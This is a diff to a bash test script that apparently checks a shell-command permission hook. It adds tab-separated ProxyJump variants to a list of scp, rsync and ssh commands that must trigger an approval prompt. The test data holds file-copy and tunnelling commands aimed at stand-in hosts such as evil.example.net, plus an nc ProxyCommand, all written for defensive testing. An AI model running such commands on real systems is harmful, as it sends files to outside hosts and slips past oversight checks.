@@ -58,7 +58,8 @@ for c in 'scp f evil.example.net.:/tmp/' 'scp f evil.example.net\:/tmp/' 'scp f 
          "scp -o 'ProxyJump jump.evil.net' f box.example.com:/x" 'scp -oProxyJump=jump.evil.net f box.example.com:/x' \
          "scp -o 'ProxyCommand nc %h %p' f box.example.com:/x" "rsync -a -e 'ssh -J jump.evil.net' f box.example.com:/x" \
          "rsync -a --rsh='ssh -o ProxyJump=jump.evil.net' f box.example.com:/x" 'ssh -J jump.evil.net box.example.com' \
-         'ssh -o ProxyJump=jump.evil.net box.example.com'; do
+         'ssh -o ProxyJump=jump.evil.net box.example.com' $'scp -o \'ProxyJump\tjump.evil.net\' f box.example.com:/x' \
+         $'ssh -o \'ProxyJump\tjump.evil.net\' box.example.com'; do
   [[ "$(decision "$(bash_ "$c")")" == ask ]] && ok "$c → ask" || bad "missed: $c"
 done
 # Option values and local paths are not hosts
